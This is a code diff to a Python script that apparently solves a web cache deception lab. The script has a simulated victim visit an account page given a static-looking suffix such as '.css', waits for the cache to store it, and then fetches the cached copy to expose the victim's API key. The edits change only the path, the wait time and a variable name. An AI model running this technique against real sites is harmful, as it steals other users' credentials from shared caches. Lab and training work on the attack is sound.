@@ -354,7 +354,7 @@ print_cache_exposure(url_with_extension, response)
 cache_status = response.headers.get("X-Cache", "").strip()
 cache_max_age = get_max_age(response)
 if cache_status.casefold().startswith("hit") and cache_max_age is not None:
-    caching_path = "/my-account" + "/wcde" + ".js"
+    caching_path = "/my-account" + "/antototototo" + ".css"
     page_to_be_cached = base_url + caching_path
     if(start_selenium(lab_id, page_to_be_cached) == 1):
         print_step(
@@ -364,19 +364,19 @@ if cache_status.casefold().startswith("hit") and cache_max_age is not None:
 
         print_step(
             "WAITING FOR CACHE EXPOSURE",
-            f"Waiting for {cache_max_age - 7} seconds to let the victim cache the page {page_to_be_cached} .",
+            f"Waiting for {cache_max_age - 11} seconds to let the victim cache the page {page_to_be_cached} .",
         )
 
-        time.sleep(cache_max_age - 7)
+        time.sleep(cache_max_age - 11)
 
-        session = requests.Session()
+        void_session = requests.Session()
         print_step(
             "CHECKING CACHE EXPOSURE",
             f"GET {page_to_be_cached} to check if the API key is exposed in the cached response.",
         )
 
         response = get_with_cache_retry(
-            session,
+            void_session,
             page_to_be_cached,
             caching_path,
             show_api_key=True,
